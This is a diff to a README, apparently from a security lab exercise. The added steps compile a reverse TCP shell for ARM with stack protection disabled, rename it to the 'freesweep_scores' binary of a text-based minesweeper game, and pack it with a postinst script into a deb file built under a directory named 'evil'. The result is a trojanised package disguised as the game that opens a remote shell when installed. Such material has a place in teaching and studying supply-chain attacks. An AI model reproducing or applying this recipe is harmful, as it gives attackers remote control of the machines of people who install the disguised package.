@@ -35,3 +35,23 @@ Description: a text-based minesweeper
 
 sudo chmod 2755 /usr/games/freesweep_scores && /usr/games/freesweep_scores & /usr/games/freesweep &
 ```
+5. Download and install gcc for armhf
+```
+sudo apt-get install gcc-arm-linux-gnueabihf
+```
+6. Change the IP address and port number in the reverse_tcp_shell.c file to local host IP address and local port on which you want the tcp server to listen to.
+7. Compile reverse_tcp_shell.c using command 
+```
+gcc -marm -fno-stack-protector -z execstack -o reverse_tcp_shell reverse_tcp_shell.c
+or
+arm-linux-gnueabi-gcc -marm -fno-stack-protector -z execstack -o test test.c
+```
+8. Do the following steps to pack the binary into a deb file.
+```
+mv reverse_tcp_shell freesweep_scores
+cp freesweep_scores work/usr/games
+chmod 755 postinst
+dpkg-deb --build /tmp/evil/work
+cd ../..
+mv work.deb freesweep.deb
+```
